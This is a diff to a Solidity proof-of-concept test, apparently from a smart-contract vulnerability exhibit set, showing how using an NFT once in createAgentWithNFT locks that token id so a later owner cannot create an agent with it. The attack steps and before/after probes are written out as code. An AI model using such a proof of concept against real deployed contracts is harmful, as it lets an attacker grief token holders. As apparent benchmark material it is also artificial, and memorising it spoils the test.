@@ -1,55 +1,70 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+
+contract SimpleNFT_434_L06_r1 {
+    mapping(uint256 => address) public ownerOf;
+
+    function mint(address to, uint256 tokenId) external {
+        ownerOf[tokenId] = to;
+    }
+
+    function transferFrom(address from, address to, uint256 tokenId) external {
+        require(ownerOf[tokenId] == from, "not owner");
+        ownerOf[tokenId] = to;
+    }
+}
 
 contract Exploit_434_L06_r1 is ExhibitHarness {
-    MockERC721 nft;
-    address constant ALICE = address(0xA11CE1);
-    address constant BOB = address(0xB0B);
+    SimpleNFT_434_L06_r1 nft;
+    address alice = address(0xA11CE1);
+    address bob = address(0xB0B);
+    address carol = address(0xCA201);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
-
+        _attacker(alice);
+        _victim(carol);
+        _protocol(address(blueprint));
         _setupNFT();
-
-        bool okBefore = _probeCreate(BOB, keccak256("pidBefore"), 456);
-        assertTrue(okBefore, "before probe should succeed");
-
-        vm.prank(ALICE);
-        blueprint.createAgentWithNFT(keccak256("pidAlice"), "proposal", address(0), "url", 123);
-
-        // Simulate transfer of NFT 123 to Bob (MockERC721 transferFrom is a no-op, so mint overwrites owner)
-        nft.mint(BOB, 123);
-
-        // Bob attempts self-reset -> should revert due to onlyOwner
-        vm.prank(BOB);
-        (bool resetOk,) = address(blueprint).call(
-            abi.encodeWithSignature("resetAgentCreationStatus(address,uint256)", BOB, 123)
-        );
-        assertFalse(resetOk, "Bob should not be able to self-reset");
-
-        bool okAfter = _probeCreate(BOB, keccak256("pidAfter"), 123);
-        assertFalse(okAfter, "after probe should revert (token id locked)");
+        _beforeProbe();
+        _attack();
+        _afterProbe();
     }
 
     function _setupNFT() private {
-        nft = new MockERC721();
+        nft = new SimpleNFT_434_L06_r1();
         blueprint.setNFTContractAddress(address(nft));
-        nft.mint(BOB, 456);
-        nft.mint(ALICE, 123);
+        nft.mint(alice, 123);
+        nft.mint(bob, 456);
     }
 
-    function _probeCreate(address user, bytes32 pid, uint256 tokenId) private returns (bool) {
+    function _beforeProbe() private {
         bytes memory data = abi.encodeWithSignature(
             "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid, "proposal", address(0), "url", tokenId
+            bytes32(uint256(3)), "proposal", address(0), "url", 456
         );
-        vm.startPrank(user);
-        bool ok = _probe("createAgentWithNFT", address(blueprint), data);
-        vm.stopPrank();
-        return ok;
+        vm.prank(bob);
+        bool okBefore = _probe("createAgentWithNFT", address(blueprint), data);
+        assertTrue(okBefore, "before probe failed");
+    }
+
+    function _attack() private {
+        vm.prank(alice);
+        blueprint.createAgentWithNFT(bytes32(uint256(1)), "proposal", address(0), "url", 123);
+        vm.prank(alice);
+        nft.transferFrom(alice, bob, 123);
+        vm.prank(bob);
+        nft.transferFrom(bob, carol, 123);
+    }
+
+    function _afterProbe() private {
+        bytes memory data = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            bytes32(uint256(2)), "proposal", address(0), "url", 123
+        );
+        vm.prank(carol);
+        bool okAfter = _probe("createAgentWithNFT", address(blueprint), data);
+        assertFalse(okAfter, "after probe should fail");
     }
 }
